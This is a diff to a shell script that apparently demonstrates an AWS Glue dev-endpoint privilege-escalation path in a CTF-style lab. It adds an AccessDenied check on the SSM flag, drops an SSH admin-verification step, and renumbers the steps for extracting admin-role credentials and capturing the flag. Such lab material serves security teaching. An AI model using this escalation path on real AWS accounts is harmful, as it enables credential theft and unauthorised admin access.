@@ -153,14 +153,19 @@ echo "Account ID: $ACCOUNT_ID"
 echo -e "${GREEN}✓ Retrieved account ID${NC}\n"
 
 # [EXPLOIT] Step 4: Verify lack of admin permissions
-echo -e "${YELLOW}Step 4: Verifying we don't have admin permissions yet${NC}"
+echo -e "${YELLOW}Step 4: Confirming starting principal cannot read SSM flag (expect AccessDenied)${NC}"
 use_starting_creds
-echo "Attempting to list IAM users (should fail)..."
-show_cmd "Attacker" "aws iam list-users --max-items 1"
-if aws iam list-users --max-items 1 &> /dev/null; then
-    echo -e "${RED}⚠ Unexpectedly have admin permissions already${NC}"
+echo "Attempting to read the CTF flag (should fail — starting principal has no ssm:GetParameter)..."
+FLAG_PARAM_NAME="/pathfinding-labs/flags/glue-002-to-admin"
+show_cmd "Attacker" "aws ssm get-parameter --name $FLAG_PARAM_NAME --region $AWS_REGION"
+PROVE_CANT_OUTPUT=$(aws ssm get-parameter --name "$FLAG_PARAM_NAME" --region "$AWS_REGION" 2>&1 || true)
+echo "$PROVE_CANT_OUTPUT"
+if echo "$PROVE_CANT_OUTPUT" | grep -q "AccessDenied\|is not authorized"; then
+    echo -e "${GREEN}✓ Confirmed: Cannot read the CTF flag without escalating (as expected)${NC}"
 else
-    echo -e "${GREEN}✓ Confirmed: Cannot list IAM users (as expected)${NC}"
+    echo -e "${RED}ERROR: Starting principal read the SSM flag without escalating.${NC}"
+    echo -e "${RED}Remove ssm:GetParameter from the starting principal's Terraform IAM policy.${NC}"
+    exit 1
 fi
 echo ""
 
@@ -260,30 +265,11 @@ fi
 echo "Endpoint Address: $ENDPOINT_ADDRESS"
 echo -e "${GREEN}✓ Retrieved endpoint connection details${NC}\n"
 
-# Step 10: Connect to endpoint and verify admin access (non-interactive)
-echo -e "${YELLOW}Step 10: Connecting to dev endpoint via SSH and verifying admin access${NC}"
-echo "The Glue dev endpoint runs with the admin role's credentials..."
-echo "Executing: aws iam list-users --max-items 3"
-echo ""
-
-# Set SSH options for non-interactive execution
 SSH_OPTIONS="-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR -o ConnectTimeout=30"
-
-# Execute AWS CLI command on the Glue dev endpoint and display output directly
-if ssh $SSH_OPTIONS -i "$SSH_KEY_PATH" "glue@${ENDPOINT_ADDRESS}" "aws iam list-users --max-items 3 --region $AWS_REGION --output table"; then
     echo ""
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED via Glue Dev Endpoint${NC}"
-else
-    echo -e "${RED}✗ Failed to list users${NC}"
-    echo "This could be due to SSH connectivity issues or endpoint not fully ready"
-    rm -f "$SSH_KEY_PATH" "${SSH_KEY_PATH}.pub"
-    exit 1
-fi
-echo ""
 
-# Step 11: Demonstrate credential extraction
-echo -e "${YELLOW}Step 11: Extracting AWS credentials from the endpoint${NC}"
+# Step 10: Demonstrate credential extraction
+echo -e "${YELLOW}Step 10: Extracting AWS credentials from the endpoint${NC}"
 echo "Retrieving the admin role credentials from the endpoint environment..."
 echo ""
 
@@ -305,8 +291,8 @@ else
 fi
 echo ""
 
-# [EXPLOIT] Step 12: Capture CTF flag via SSH on the Glue dev endpoint
-echo -e "${YELLOW}Step 12: Capturing CTF flag from SSM Parameter Store${NC}"
+# [EXPLOIT] Step 11: Capture CTF flag via SSH on the Glue dev endpoint
+echo -e "${YELLOW}Step 11: Capturing CTF flag from SSM Parameter Store${NC}"
 echo "The Glue dev endpoint runs as the admin role — using the SSH session to call ssm:GetParameter..."
 echo ""
 FLAG_PARAM_NAME="/pathfinding-labs/flags/glue-002-to-admin"
